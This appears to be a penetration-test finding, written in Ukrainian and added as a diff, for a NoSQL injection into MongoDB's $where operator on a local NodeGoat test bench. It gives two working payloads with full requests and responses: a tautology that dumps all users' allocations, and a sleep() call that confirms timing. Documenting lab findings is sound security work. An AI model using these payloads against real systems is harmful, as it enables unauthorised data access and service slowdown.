@@ -1,0 +1,26 @@
+V-02. NoSQL-ін'єкція в оператор $where (GET /allocations)
+Ціль: http://127.0.0.1:4000 (власний ізольований стенд)
+Час: 2026-12-10T15:08:13.813Z
+
+Запит 1 (обхід фільтра):
+GET /allocations/2?threshold=1'%3B%20return%201%20%3D%3D%20'1 HTTP/1.1
+Host: 127.0.0.1:4000
+Cookie: connect.sid=s%3AHbHoqQ…
+
+Відповідь 1:
+HTTP/1.1 200
+
+Asset Allocations for Will Smith
+Asset Allocations for Node Goat Admin
+Asset Allocations for John Doe
+Asset Allocations for Olena Koval
+Asset Allocations for Test User
+Asset Allocations for Test User
+Asset Allocations for Test User
+
+Запит 2 (виконання sleep() у MongoDB):
+GET /allocations/2?threshold=0'%3B%20sleep(400)%3B%20return%20'1 HTTP/1.1
+Host: 127.0.0.1:4000
+Cookie: connect.sid=s%3AHbHoqQ…
+
+Відповідь 2: отримана через 3245 мс; документів у колекції allocations: 8 (≈ 8 × 400 мс)
